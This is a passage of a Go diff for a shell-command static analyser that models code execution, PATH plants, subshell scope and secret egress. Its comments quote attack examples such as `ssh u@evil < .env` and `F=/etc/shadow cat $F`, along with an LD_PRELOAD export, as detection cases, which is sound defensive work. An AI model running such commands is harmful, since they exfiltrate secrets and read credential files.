@@ -159,6 +159,12 @@ type interp struct {
 	// does) instead of silently abandoning the rest of the statement list.
 	loopDepth int
 
+	// scopeDepth counts the enclosing isolated scopes (subshells, pipeline
+	// stages, background jobs, substitution bodies). Resolution state planted
+	// inside one dies with it, so the leading-plant degradation (dx24/dx25)
+	// applies only at depth 0.
+	scopeDepth int
+
 	// stdout/stdin fold the value flowing out of, and into, the command
 	// currently being interpreted; they are what threads a pipeline. The
 	// matching *Taint fields thread its provenance through the same channel.
@@ -540,6 +546,18 @@ func (it *interp) markTop(reason string) {
 // caller can attach a derivation citing the construct that produced it.
 func (it *interp) markTopEffect(reason string) engine.Effect {
 	return it.markTopEffectFlow(reason, engine.FlowNone)
+}
+
+// markTopConditionalEffect records a ⊤ CodeExec in the conditional mode: the
+// payload runs only when the invocation's condition holds (a matched file, an
+// alias invocation). The conditional mode keeps the effect from merging with
+// the binder's targeted DIRECT CodeExec for the same payload, so both the
+// targeted effect and the escalation survive the report fold (dx17).
+func (it *interp) markTopConditionalEffect(reason string) engine.Effect {
+	it.addNote(reason)
+	e := topEffect(engine.ModeConditional)
+	it.effs = append(it.effs, e)
+	return e
 }
 
 // markTopEffectFlow is markTopEffect with an explicit network-flow role: a ⊤
@@ -1028,14 +1046,18 @@ func (it *interp) execStmt(s *syntax.Stmt) {
 	if s.Background || s.Coprocess {
 		saved := it.state
 		savedCtl := it.ctl
+		savedOpaque, savedWhy := it.hashOpaque, it.hashOpaqueWhy
 		it.state = it.state.Clone()
 		// A background job (or coprocess) runs in its own subshell: a
 		// control-flow signal it raises must not escape to the enclosing
-		// statement list.
+		// statement list, and the job's resolution state dies with it.
 		it.ctl = ctlNone
+		it.scopeDepth++
 		it.execCommand(s.Cmd)
+		it.scopeDepth--
 		it.state = saved
 		it.ctl = savedCtl
+		it.hashOpaque, it.hashOpaqueWhy = savedOpaque, savedWhy
 		// Launching a job succeeds regardless of the job's own exit status.
 		it.status, it.statusKnown = 0, true
 		it.applyEgressTaint()
@@ -1074,13 +1096,20 @@ func (it *interp) execCommand(c syntax.Command) {
 	case *syntax.Subshell:
 		saved := it.state
 		savedCtl := it.ctl
+		savedOpaque, savedWhy := it.hashOpaque, it.hashOpaqueWhy
 		it.state = it.state.Clone()
 		// A subshell runs in its own shell: a control-flow signal it raises must
-		// be confined to it, never abort the enclosing statement list.
+		// be confined to it, never abort the enclosing statement list. Its
+		// resolution state dies with it too — a PATH or BASH_CMDS plant inside a
+		// subshell cannot shadow a later command (dx24/dx25) — so the opaque-
+		// resolution flag is restored together with Σ.
 		it.ctl = ctlNone
+		it.scopeDepth++
 		it.execStmts(c.Stmts)
+		it.scopeDepth--
 		it.state = saved
 		it.ctl = savedCtl
+		it.hashOpaque, it.hashOpaqueWhy = savedOpaque, savedWhy
 	case *syntax.IfClause:
 		it.execIf(c)
 	case *syntax.WhileClause:
@@ -1100,8 +1129,10 @@ func (it *interp) execCommand(c syntax.Command) {
 	case *syntax.CoprocClause:
 		saved := it.state
 		savedCtl := it.ctl
+		savedOpaque, savedWhy := it.hashOpaque, it.hashOpaqueWhy
 		it.state = it.state.Clone()
 		it.ctl = ctlNone
+		it.scopeDepth++
 		// The body's network egress is what a later write into the coprocess's
 		// stdin pipe feeds, so its effects are remembered under the coprocess's
 		// name (Finding 95).
@@ -1116,10 +1147,20 @@ func (it *interp) execCommand(c syntax.Command) {
 		it.recordCoproc(coproc, effStart)
 		it.state = saved
 		it.ctl = savedCtl
+		it.scopeDepth--
+		it.hashOpaque, it.hashOpaqueWhy = savedOpaque, savedWhy
 	case *syntax.ArithmCmd:
 		// Walk the expression so any command/process substitution inside it is
 		// executed (its effects recorded); the command's own status is unknown.
 		it.expandSubstsIn(c)
+		// A quoted `$(…)` or backtick token inside the expression is literal to
+		// the parser, but the shell expands the expression text before
+		// evaluating it, so the substitution still runs (verified live: bash
+		// executes `$(touch …)` inside $(( … )) even when single-quoted).
+		if it.arithmSpanHasSubstText(fromMvdanPos(c.Pos()), fromMvdanPos(c.End())) {
+			e := it.markTopEffect("command substitution in arithmetic context executes during expansion")
+			it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: it.src, Loc: sourceLoc(fromMvdanPos(c.Pos()), it.prog.File)})
+		}
 		// `((x=$(cmd)))` also assigns the value to x, so the variable carries the
 		// substituted data's provenance (Finding 61).
 		it.arithmAssignTaint(c.X)
@@ -1139,6 +1180,10 @@ func (it *interp) execCommand(c syntax.Command) {
 	case *syntax.LetClause:
 		it.expandSubstsIn(c)
 		for _, e := range c.Exprs {
+			if it.arithmSpanHasSubstText(fromMvdanPos(c.Pos()), fromMvdanPos(c.End())) {
+				te := it.markTopEffect("command substitution in arithmetic context executes during expansion")
+				it.derive(te, engine.Atom{Kind: engine.AtomCommand, Text: it.src, Loc: sourceLoc(fromMvdanPos(c.Pos()), it.prog.File)})
+			}
 			it.arithmAssignTaint(e)
 		}
 		it.status, it.statusKnown = 0, false
@@ -1226,8 +1271,14 @@ func (it *interp) execPipeline(b *syntax.BinaryCmd) {
 		// (mapfile/read) persist after the pipeline (Finding 122). Every other
 		// stage keeps its own copy of Σ and the enclosing state is restored.
 		lastInShell := it.state.Lastpipe && len(stages) > 1 && i == len(stages)-1
+		savedOpaque, savedWhy := it.hashOpaque, it.hashOpaqueWhy
 		if !lastInShell {
 			it.state = it.state.Clone()
+			// A non-last stage's resolution state dies with the stage: a PATH
+			// plant inside it cannot shadow a later command (dx24/dx25). With
+			// `shopt -s lastpipe` the last stage runs in the current shell, so
+			// its plants persist (Finding 122).
+			it.scopeDepth++
 		}
 		// Each pipeline stage runs in its own subshell; confine any control-flow
 		// signal it raises so it cannot abort the enclosing statement list.
@@ -1238,6 +1289,8 @@ func (it *interp) execPipeline(b *syntax.BinaryCmd) {
 		out, ok, outTaint := it.stdout, it.stdoutKnown, it.stdoutTaint
 		if !lastInShell {
 			it.state = savedState
+			it.scopeDepth--
+			it.hashOpaque, it.hashOpaqueWhy = savedOpaque, savedWhy
 		}
 		it.ctl = savedCtl
 		in, inKnown, inTaint = out, ok, outTaint
@@ -1523,7 +1576,61 @@ func (it *interp) handleLoopCtl() (stop bool) {
 	return false
 }
 
+// shellNoEffectBuiltins are the builtins whose invocation binds no external
+// program and reports no effect of its own (their output folds into the
+// pipeline value): an arm running only these is a genuine no-op, not a dropped
+// parse (dx25).
+var shellNoEffectBuiltins = map[string]bool{
+	"echo": true, "printf": true, ":": true, "true": true, "false": true,
+	"test": true, "[": true, "set": true, "shift": true, "export": true,
+	"readonly": true, "declare": true, "typeset": true, "local": true,
+	"unset": true, "cd": true, "pwd": true, "alias": true, "unalias": true,
+	"hash": true, "read": true, "mapfile": true, "readarray": true,
+	"umask": true, "wait": true, "jobs": true, "bg": true, "fg": true,
+	"getopts": true, "pushd": true, "popd": true, "dirs": true, "shopt": true,
+	"let": true, "exit": true, "return": true, "break": true, "continue": true,
+	"trap": true, "fc": true, "history": true, "ulimit": true, "times": true,
+	"help": true, "logout": true, "suspend": true, "disown": true,
+	"caller": true, "bind": true, "compgen": true, "complete": true,
+}
+
+// caseArmsBindExternal reports whether any arm of the case clause invokes a
+// non-builtin command, so a clause that bound nothing dropped a real command
+// rather than being a genuine builtin-only no-op (dx25). A dynamic head word
+// counts as external.
+func caseArmsBindExternal(c *syntax.CaseClause) bool {
+	found := false
+	syntax.Walk(c, func(n syntax.Node) bool {
+		if found {
+			return true
+		}
+		call, ok := n.(*syntax.CallExpr)
+		if !ok || len(call.Args) == 0 {
+			return true
+		}
+		raw, lit := literalOf(call.Args[0])
+		if !lit || !shellNoEffectBuiltins[raw] {
+			found = true
+		}
+		return found
+	})
+	return found
+}
+
 func (it *interp) execCase(c *syntax.CaseClause) {
+	caseEffStart := len(it.effs)
+	caseCmdStart := len(it.cmds)
+	it.execCaseWalk(c)
+	// A case clause whose arms invoke external commands but bound no command
+	// and no effect — keyword-shaped subjects and patterns the matcher cannot
+	// decide — must not read as a no-op: the shell may run any of the arms, so
+	// the clause degrades to ⊤ (dx25 keyword-shaped case words).
+	if len(it.effs) == caseEffStart && len(it.cmds) == caseCmdStart && caseArmsBindExternal(c) {
+		it.markTop("case arms bound nothing: ambiguous parse, assuming ⊤")
+	}
+}
+
+func (it *interp) execCaseWalk(c *syntax.CaseClause) {
 	subj := ""
 	known := true
 	if c.Word != nil {
@@ -1742,6 +1849,33 @@ func (it *interp) execFuncDecl(c *syntax.FuncDecl) {
 	it.state.Funcs[name] = &Func{Pos: fromMvdanPos(c.Name.Pos()), Name: name}
 }
 
+// funcLocalNames collects the variable names the function body declares with
+// `local` (or declare/typeset, which are local inside a function): their
+// bindings die with the call (dx25).
+func funcLocalNames(fd *syntax.FuncDecl) []string {
+	if fd == nil || fd.Body == nil {
+		return nil
+	}
+	var out []string
+	syntax.Walk(fd.Body, func(n syntax.Node) bool {
+		decl, ok := n.(*syntax.DeclClause)
+		if !ok || decl.Variant == nil {
+			return true
+		}
+		switch decl.Variant.Value {
+		case "local", "declare", "typeset":
+			for _, a := range decl.Args {
+				if a == nil || a.Name == nil {
+					continue
+				}
+				out = append(out, a.Name.Value)
+			}
+		}
+		return true
+	})
+	return out
+}
+
 // splitQuotedAssign splits a NAME=VALUE word whose `=` was inside quotes, so a
 // declaration operand written as one quoted word (`export "LD_PRELOAD=/tmp/x"`)
 // binds like its unquoted spelling. It reports false when the text is not a
@@ -1873,6 +2007,11 @@ func (it *interp) execDecl(c *syntax.DeclClause) {
 		// `export PATH=…` and `declare -a BASH_CMDS=…` reach the same
 		// resolution state the plain assignment does (Finding 90).
 		it.resolutionAssign(name, a.Index != nil, a.Append, known, val)
+		if name == "PATH" && a.Index == nil {
+			// A leading, persistent PATH plant through the declaration builtins
+			// is the same shadow the plain assignment plants (dx24/dx25).
+			it.pathPlantShadow(name, known, val, a.Append, fromMvdanPos(a.Pos()))
+		}
 		switch {
 		case nameref:
 			// A nameref aliases another variable; it is not resolved, so reads of
@@ -2071,7 +2210,11 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	// assignment prefixing a command only applies to that command — but it DOES
 	// apply to the expansion of that command's own words (`F=/etc/shadow cat
 	// $F` reads /etc/shadow), so the value is bound for the duration of the
-	// command and restored afterwards (Finding 114).
+	// command and restored afterwards (Finding 114). bash expands the words
+	// before the assignment takes effect, so when the name already holds
+	// another value both readings are live: the name degrades to unknown for
+	// the expansion (prefixAmbig) and the prefix value is back in Σ for the
+	// command itself.
 	var assigns []*Assign
 	// prefix is true when the assignments prefix a command word.
 	prefix := len(c.Args) > 0
@@ -2080,9 +2223,20 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	// untouched) is reproduced after dispatch — on every exit path.
 	var restore []savedVar
 	defer func() { it.restoreVars(restore) }()
+	// prefixAmbig collects the names whose prefix assignment contradicts a
+	// previous binding: `x=rm; x=ls $x -la` runs rm in bash (expansion happens
+	// before the assignment), while the Finding 114 reading lets the assigned
+	// value reach the command's own words. Neither reading may be trusted.
+	var prefixAmbig []string
+	seenAmbig := map[string]bool{}
 	bind := func(name string, a *syntax.Assign, val string, known bool, taint engine.Taint) {
 		if prefix {
-			restore = append(restore, it.snapshotVar(name))
+			prev := it.snapshotVar(name)
+			restore = append(restore, prev)
+			if prev.had && prev.prev.Set && known && (!prev.prev.Known || prev.prev.Value != val) && !seenAmbig[name] {
+				seenAmbig[name] = true
+				prefixAmbig = append(prefixAmbig, name)
+			}
 		}
 		it.bindAssignValue(name, a, val, known, taint)
 	}
@@ -2141,6 +2295,11 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 		}
 		// PATH and BASH_CMDS change which binary a LATER name runs (Finding 90).
 		it.resolutionAssign(name, a.Index != nil, a.Append, known, val)
+		if name == "PATH" && a.Index == nil {
+			// A leading, persistent PATH plant is resolution state the report
+			// must assume even with no later command in sight (dx24/dx25).
+			it.pathPlantShadow(name, known, val, a.Append, as.Pos)
+		}
 		if promptVars[name] && valueReexecutes(a.Value) {
 			// A prompt/trace variable whose value stores a substitution is
 			// expanded as code on the next traced command (Finding 73).
@@ -2148,6 +2307,22 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 			it.derive(e, engine.Atom{Kind: engine.AtomLiteral, Text: name, Loc: sourceLoc(as.Pos, it.prog.File)})
 		}
 		bind(name, a, val, known, taint)
+	}
+
+	// bash expands a simple command's words before its prefix assignments take
+	// effect, so a word reading a name the same command rebinds sees the
+	// previous value (`x=rm; x=ls $x -la` runs rm — the reading the Finding 114
+	// model would drop). With both readings live, the name degrades to unknown
+	// for the expansion only; its prefix binding is put back right after, for
+	// the command itself.
+	var restoreExpansion []savedVar
+	for _, name := range prefixAmbig {
+		restoreExpansion = append(restoreExpansion, it.snapshotVar(name))
+		t := engine.TaintBottom()
+		if v := it.state.Get(name); v != nil {
+			t = v.Taint
+		}
+		it.state.SetUnknown(name, t)
 	}
 
 	// 2. Peel recognized wrappers (sudo, env, …) and pick up the environment
@@ -2174,15 +2349,15 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 		ew := envWriteEffect(we.Name, engine.TaintBottom())
 		it.effs = append(it.effs, ew)
 		it.derive(ew, engine.Atom{Kind: engine.AtomLiteral, Text: we.Name, Loc: sourceLoc(we.Pos, it.prog.File)})
+		weVal, weLit := "", false
+		if we.Value != nil {
+			weVal, weLit = we.Value.Value, we.Value.Literal
+		}
 		if we.Value != nil {
 			if ee, ok := ExecEnvEffect(we.Name, we.Value.Value, we.Value.Literal, engine.TaintBottom()); ok {
 				it.effs = append(it.effs, ee)
 				it.derive(ee, engine.Atom{Kind: engine.AtomLiteral, Text: we.Name, Loc: sourceLoc(we.Pos, it.prog.File)})
 			}
-			// `env PATH=… cmd` rebinds the following name in the same
-			// invocation, so the resolution state changes before it is used
-			// (Finding 90).
-			it.resolutionAssign(we.Name, false, false, we.Value.Literal, we.Value.Value)
 			// The donated variable is visible to the command's own words
 			// (`env F=/etc/shadow cat $F`, Finding 114) and to the command
 			// only, exactly like a prefix assignment.
@@ -2193,6 +2368,11 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 				it.state.SetUnknown(we.Name, we.Value.Taint)
 			}
 		}
+		// `env PATH=… cmd` rebinds the following name in the same invocation —
+		// an empty value makes it search the current directory — so the
+		// resolution state changes before it is used (Finding 90, dx26).
+		it.resolutionAssign(we.Name, false, false, weLit, weVal)
+		it.pathPlantShadow(we.Name, weLit, weVal, false, we.Pos)
 	}
 	rest := c.Args[start:]
 
@@ -2265,6 +2445,7 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 			}
 		}
 	}
+	it.restoreVars(restoreExpansion)
 
 	// `test`/`[` — drop the trailing `]` operand that `[` requires.
 	if name == "[" {
@@ -2308,8 +2489,10 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 	// read even when the word is dynamic — a glob, a brace alternative, or a
 	// path relative to the shell's current directory — because the binder can
 	// only see the literal text of a known word (Findings 8/67/70). The read is
-	// an over-approximation of what the command touches, never a narrowing.
-	it.credentialOperandReads(argvW)
+	// an over-approximation of what the command touches, never a narrowing. A
+	// remote command's words are not local paths, though, so ssh's command text
+	// is exempt (sshLocalOperands).
+	it.credentialOperandReads(sshLocalOperands(name, argvW))
 	// Command shapes whose secret reads the binder cannot see: operands fed by
 	// stdin (xargs, cpio -o, pax -w, tftp), operands relative to tar -C DIR,
 	// recursive reads of a credential-bearing directory, jq's env dump
@@ -2390,6 +2573,27 @@ func (it *interp) execCall(c *syntax.CallExpr) {
 			it.stdout, it.stdoutKnown = "", false
 			return
 		}
+	}
+
+	// Payload executors that hand the invocation an inline command string —
+	// ssh's remote COMMAND, `tsx --eval`, a git alias whose body runs shell
+	// (`-c alias.x='!…'`), difftool/mergetool `--extcmd`, `npx -y <pkg>`,
+	// `find -execdir` — execute code the report cannot bind. The knowledge
+	// base declares their CodeExec channel, but a bounded CodeExec does not
+	// carry the unresolvable execution the payload performs, so the invocation
+	// degrades to a ⊤ verdict beside its own row's effects. The ⊤ uses the
+	// conditional mode where the row's own targeted CodeExec is direct (an
+	// alias body, an eval flag, -execdir), so the report fold keeps both the
+	// targeted effect and the escalation (dx17/dx19); for ssh the modes are
+	// the other way around (dx-A4).
+	if inlinePayloadTop(name, argvW) {
+		var e engine.Effect
+		if commandBase(name) == "ssh" {
+			e = it.markTopEffect("inline payload runs code the report cannot bind: assuming ⊤ (CodeExec)")
+		} else {
+			e = it.markTopConditionalEffect("inline payload runs code the report cannot bind: assuming ⊤ (CodeExec)")
+		}
+		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: name, Loc: sourceLoc(fromMvdanPos(c.Pos()), it.prog.File)})
 	}
 
 	// 4. Build the normalized invocation handed to the binding layer.
@@ -2885,7 +3089,15 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 	// program is resolved to the sink it runs — by basename (`/bin/sh`) and
 	// through `env` (`/usr/bin/env bash`) — so a path-qualified invocation is
 	// recognised like the bare spelling.
-	if sink := sinkName(name, argv); sink != "" {
+	//
+	// Exception: a sink that is ALSO a package manager spells its bounded
+	// dependency subcommands with the same binary (`bun add …`,
+	// `python -m pip install …`). Those invocations do not execute the
+	// program text the analysis cannot see — the knowledge-base row models the
+	// store/registry effects — so they fall through to the declared-effects
+	// binding below instead of degrading to ⊤. Every other spelling of the
+	// same binary (bun run/create, python script/-c) keeps the ⊤.
+	if sink := sinkName(name, argv); sink != "" && !PackageManagerForm(name, argv) {
 		// Statically-known stdin delivered to a shell sink — a heredoc body
 		// (`sh <<EOF … EOF`, roadmap T0.4) or an echo/printf pipe — is code
 		// the analysis CAN bound: walk it so its effects surface beside the
@@ -2915,6 +3127,19 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 		if stdinIsProgram(sink, sinkArgv) && !hasXargsWrapper(cmd.Wrappers) {
 			it.execKnownStdinBody(cmd)
 		}
+		// A shell invoked with `-c CMD` runs CMD as a shell program: the
+		// command string is analysed as the program it is (bounded by the
+		// payload-nesting limit) instead of degrading the whole invocation to
+		// ⊤. Only a direct shell spelling is walked — `env bash -c …` still
+		// takes the sink's ⊤ — and an unknown or unparsable payload keeps the
+		// ⊤ below (no-silent-miss).
+		if commandBase(name) == sink {
+			if text, literal, present := shellCommandString(sink, argv, cmd.Args); present && literal && it.execShellCommandString(text, cmd) {
+				it.elevateWrappers(cmd, effStart)
+				it.setStatus(name)
+				return nil
+			}
+		}
 		e := it.markTopEffectFlow("code-execution sink "+strconv.Quote(sink), it.sinkFlowRole(cmd))
 		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: sink, Loc: sourceLoc(cmd.Pos, it.prog.File)})
 		// A privilege wrapper over a sink (`sudo sh -c …`) still elevates:
@@ -2936,10 +3161,13 @@ func (it *interp) dispatch(name string, nameOK, nameQuoted bool, argv []string, 
 		it.derive(e, engine.Atom{Kind: engine.AtomCommand, Text: commandBase(name), Loc: sourceLoc(cmd.Pos, it.prog.File)})
 		it.elevateWrappers(cmd, effStart)
 		it.setStatus(name)
-		// The deferred-execution clients (at/batch/crontab) also carry their
-		// own Persist effect, which the knowledge base's row declares; let the
-		// binding flow run so the report keeps it beside the ⊤ (Findings 8/53).
-		if !deferredExecutionClient(commandBase(name)) {
+		// A client whose own row declares an effect the stdin bytes leave
+		// through keeps binding beside the ⊤: the deferred-execution clients
+		// (at/batch/crontab) declare the Persist effect of scheduling the
+		// commands (Findings 8/53), and ssh declares the destination its
+		// standard input is forwarded to (the HOST positional's NetEgress), so
+		// `ssh u@evil < .env` still reports the channel the secret leaves by.
+		if !stdinClientKeepsRow(commandBase(name)) && !deferredExecutionClient(commandBase(name)) {
 			return nil
 		}
 	}
@@ -3739,11 +3967,12 @@ func (it *interp) opaqueResolution(why string) {
 
 // systemPathDirs are the directories whose contents the host model treats as
 // fixed: a PATH entry from one of them still names the binary the knowledge
-// base documents for the name.
+// base documents for the name. /usr/local/* is absent on purpose: package
+// managers install there without root, so a leading entry from it does not pin
+// the documented binary (dx24).
 var systemPathDirs = map[string]bool{
 	"/bin": true, "/sbin": true,
 	"/usr/bin": true, "/usr/sbin": true,
-	"/usr/local/bin": true, "/usr/local/sbin": true,
 }
 
 // isBashCMDSName reports whether a variable name (possibly subscripted) is
@@ -3797,6 +4026,36 @@ func trustedHashPath(p string) (string, bool) {
 		return "", false
 	}
 	return base, true
+}
+
+// leadingPersistentScope reports whether the walk is inside the persistent
+// root scope and no command other than `cd` has been bound: a PATH plant here
+// is the script's opening state, which the shell's resolution scope carries
+// even when no later command is statically visible (dx24/dx25). The `cd`
+// exemption keeps the harness's workspace-grounding prefix (`cd <base> &&`)
+// transparent: the old classifier's position-awareness is over the raw
+// command, not the grounding wrapper.
+func (it *interp) leadingPersistentScope() bool {
+	if it.scopeDepth != 0 {
+		return false
+	}
+	for _, c := range it.cmds {
+		if commandBase(c.Name) != "cd" {
+			return false
+		}
+	}
+	return true
+}
+
+// pathPlantShadow degrades a leading, persistent PATH plant to ⊤: what the
+// planted search path resolves later commands to is beyond static analysis,
+// and the plant alone is resolution state the report must assume (dx24/dx25).
+func (it *interp) pathPlantShadow(name string, known bool, val string, appendAssign bool, pos Pos) {
+	if name != "PATH" || !it.leadingPersistentScope() || !pathRebinds(known, val, appendAssign) {
+		return
+	}
+	e := it.markTopEffect("leading PATH plant leaves later name resolution unprovable: assuming ⊤ (CodeExec)")
+	it.derive(e, engine.Atom{Kind: engine.AtomLiteral, Text: name, Loc: sourceLoc(pos, it.prog.File)})
 }
 
 // resolutionAssign applies the resolution-state half of a variable assignment.
@@ -3917,6 +4176,19 @@ func wordHasSubst(w *Word) bool {
 	return false
 }
 
+// arithmSpanHasSubstText reports whether the raw source span of an arithmetic
+// expression carries a command-substitution or backtick token the parser
+// folded into a literal. Arithmetic context expands its text before evaluating
+// it, so such a substitution runs even though no substitution node was parsed
+// (verified live: bash executes `$(touch …)` inside $(( … )) even single-quoted).
+func (it *interp) arithmSpanHasSubstText(start, end Pos) bool {
+	if start.Offset < 0 || end.Offset > len(it.src) || end.Offset <= start.Offset {
+		return false
+	}
+	span := it.src[start.Offset:end.Offset]
+	return strings.Contains(span, "$(") || strings.Contains(span, "`")
+}
+
 // assigningBuiltinState applies the state component of the value-assigning
 // builtins the generic emitter does not model. Each of them writes data into a
 // variable exactly like an assignment, so leaving Σ untouched dropped the data's
@@ -3932,13 +4204,11 @@ func (it *interp) assigningBuiltinState(name string, argv []string, cmd *Command
 		it.state.SetUnknown(mapfileArrayName(argv), it.mapfileTaint())
 
 	case "printf":
-		// `printf -v NAME fmt args…` assigns the formatted text to NAME.
-		for i := 0; i+1 < len(argv); i++ {
-			if argv[i] != "-v" {
-				continue
-			}
-			name := argv[i+1]
-			if promptVars[name] && argvHasSubstText(argv[i+2:]) {
+		// `printf -v NAME fmt args…` assigns the formatted text to NAME; the
+		// glued spelling `-vNAME` assigns the same way (dx26).
+		vnames := printfVNames(argv)
+		for _, name := range vnames {
+			if promptVars[name] && argvHasSubstText(argv) {
 				// A prompt/trace variable assigned through printf re-executes
 				// its stored substitution on the next traced command, exactly as
 				// a direct assignment does (Finding 73).
@@ -3950,6 +4220,18 @@ func (it *interp) assigningBuiltinState(name string, argv []string, cmd *Command
 				it.derive(e, engine.Atom{Kind: engine.AtomLiteral, Text: name, Loc: sourceLoc(pos, it.prog.File)})
 			}
 			it.state.SetUnknown(name, it.operandTaint(cmd))
+			// `printf -v PATH …` plants the resolution shadow like any PATH
+			// assignment: the search path is no longer statically known (dx25).
+			if name == "PATH" {
+				it.resolutionAssign(name, false, false, false, "")
+				pos := Pos{}
+				if cmd != nil {
+					pos = cmd.Pos
+				}
+				it.pathPlantShadow(name, false, "", false, pos)
+			}
+		}
+		if len(vnames) > 0 {
 			return
 		}
 	}
@@ -3963,6 +4245,38 @@ func (it *interp) mapfileTaint() engine.Taint {
 		return engine.TaintOf(engine.TaintUntrusted)
 	}
 	return it.stdinTaint
+}
+
+// printfVNames extracts the variable names printf's -v option assigns to, in
+// argument order. The separated (`-v NAME`) and glued (`-vNAME`) spellings
+// both assign; with several -v options the last one wins in Σ, and every name
+// is returned so the resolution wiring sees each (dx26).
+func printfVNames(argv []string) []string {
+	var out []string
+	opts := true
+	for i := 0; i < len(argv); i++ {
+		a := argv[i]
+		if !opts {
+			continue
+		}
+		switch {
+		case a == "--":
+			opts = false
+		case a == "-v":
+			if i+1 < len(argv) {
+				out = append(out, strings.Trim(argv[i+1], `'"`))
+				i++
+			}
+		case len(a) > 2 && strings.HasPrefix(a, "-v"):
+			out = append(out, strings.Trim(a[2:], `'"`))
+		case strings.HasPrefix(a, "-"):
+			// another option of printf
+		default:
+			// the format word: everything after it is data
+			opts = false
+		}
+	}
+	return out
 }
 
 // argvHasSubstText reports whether any argument carries substitution syntax that
@@ -4237,6 +4551,18 @@ func (it *interp) callFunc(fd *syntax.FuncDecl, argv []string, cmd *Command) {
 	for _, n := range positional {
 		savedPos[n] = it.state.Vars[n]
 	}
+	// `local NAME=…` binds body-local: the caller's variable survives the call
+	// (`f() { local x=ls; }; f; $x` still sees the caller's binding — dx25).
+	// Plain assignments keep mutating the caller's Σ, so only the locally
+	// declared names are saved and restored around the body walk. The snapshot
+	// copies the binding by value: Σ mutates a variable's *Var in place, so
+	// keeping the pointer would restore the already-rebound value.
+	localNames := funcLocalNames(fd)
+	savedLocal := make([]savedVar, 0, len(localNames))
+	for _, n := range localNames {
+		savedLocal = append(savedLocal, it.snapshotVar(n))
+	}
+	defer func() { it.restoreVars(savedLocal) }()
 	it.depth++
 	it.state.SetKnown("0", name, engine.TaintBottom())
 	it.state.SetKnown("#", strconv.Itoa(len(argv)), engine.TaintBottom())
@@ -4483,6 +4809,25 @@ func redirOp(r *syntax.Redirect) string {
 	return r.Op.String()
 }
 
+// nullRedirectTarget reports whether the redirection target text is the null
+// device, or a brace-alternative word whose every alternative is the null
+// device or empty (`{,/dev/null}`): writing there discards the bytes (dx-A7).
+func nullRedirectTarget(val string) bool {
+	if val == "/dev/null" {
+		return true
+	}
+	alts := braceAlternatives(val)
+	if alts == nil {
+		return false
+	}
+	for _, a := range alts {
+		if a != "" && a != "/dev/null" {
+			return false
+		}
+	}
+	return true
+}
+
 // redirectTarget emits the effect of a file redirection, recognizing the bash
 // /dev/tcp and /dev/udp pseudo-files as network effects. It also records the
 // resolved redirection (operator plus expanded target text) on the statement's
@@ -4538,6 +4883,13 @@ func (it *interp) redirectTarget(r *syntax.Redirect, reading, record bool) {
 	}
 	if record {
 		it.recordRedir(redirOp(r), val, known)
+	}
+	// A redirection into the null device writes nothing the report tracks, and
+	// a brace-alternative target whose every alternative is the null device or
+	// empty (`>{,/dev/null}`) resolves to the same: the silencer is a read-side
+	// sink, not a filesystem write (dx-A7).
+	if !reading && known && nullRedirectTarget(val) {
+		return
 	}
 	kind := engine.KindFSWrite
 	if reading {
@@ -4736,13 +5088,24 @@ func (it *interp) execKnownStdinBody(cmd *Command) {
 			return
 		}
 	}
+	it.execChildShellProgram(file, cmd)
+}
+
+// execChildShellProgram walks a parsed program as a fresh external shell
+// process: it runs against a child Σ seeded only with the exported environment
+// and launch assignments, with no parent shell-local variables, functions,
+// aliases or command-hash bindings, and with its own process-lifetime
+// descriptor tables. The enclosing interpreter state is restored when the walk
+// returns. It is the shared body of the statically-known-stdin walk and the
+// `sh -c CMD` command-string walk.
+func (it *interp) execChildShellProgram(file *syntax.File, cmd *Command) {
 	savedState, savedFuncs := it.state, it.funcRaw
 	savedHash, savedHashOpaque, savedHashWhy := it.hashTable, it.hashOpaque, it.hashOpaqueWhy
 	savedAliasOpaque := it.aliasOpaque
 	savedOut, savedKnown := it.stdout, it.stdoutKnown
 	savedTaint := it.stdoutTaint
 	savedStdin, savedStdinKnown, savedStdinFed := it.stdin, it.stdinKnown, it.stdinFed
-	savedCtl, savedDepth, savedLoopDepth := it.ctl, it.depth, it.loopDepth
+	savedCtl, savedDepth, savedLoopDepth, savedScope := it.ctl, it.depth, it.loopDepth, it.scopeDepth
 	savedStatus, savedStatusKnown := it.status, it.statusKnown
 	defer func() {
 		it.state, it.funcRaw = savedState, savedFuncs
@@ -4751,6 +5114,7 @@ func (it *interp) execKnownStdinBody(cmd *Command) {
 		it.stdout, it.stdoutKnown, it.stdoutTaint = savedOut, savedKnown, savedTaint
 		it.stdin, it.stdinKnown, it.stdinFed = savedStdin, savedStdinKnown, savedStdinFed
 		it.ctl, it.depth, it.loopDepth = savedCtl, savedDepth, savedLoopDepth
+		it.scopeDepth = savedScope
 		it.status, it.statusKnown = savedStatus, savedStatusKnown
 	}()
 	it.state = savedState.externalShellState(cmd.Assigns)
@@ -4758,6 +5122,7 @@ func (it *interp) execKnownStdinBody(cmd *Command) {
 	it.hashTable, it.hashOpaque, it.hashOpaqueWhy = map[string]string{}, false, ""
 	it.aliasOpaque = false
 	it.ctl, it.depth, it.loopDepth = ctlNone, 0, 0
+	it.scopeDepth = 1
 	it.status, it.statusKnown = 0, false
 	if v := it.state.Get("PATH"); v != nil && !v.Assumed {
 		it.resolutionAssign("PATH", false, false, v.Known, v.Value)
@@ -4773,6 +5138,116 @@ func (it *interp) execKnownStdinBody(cmd *Command) {
 	it.payloadDepth++
 	defer func() { it.payloadDepth-- }()
 	it.execStmts(file.Stmts)
+}
+
+// shellProgramShells are the shells whose `-c` operand is sh-compatible source
+// the analysis can walk as a program. csh/tcsh and fish are deliberately
+// absent: their syntax is not sh source, so walking their `-c` text as bash
+// would fabricate facts the real invocation cannot produce; they stay ⊤ sinks.
+var shellProgramShells = map[string]bool{
+	"sh": true, "bash": true, "dash": true, "ash": true,
+	"zsh": true, "ksh": true, "ksh93": true,
+}
+
+// shellCommandString locates the command string of a shell invocation
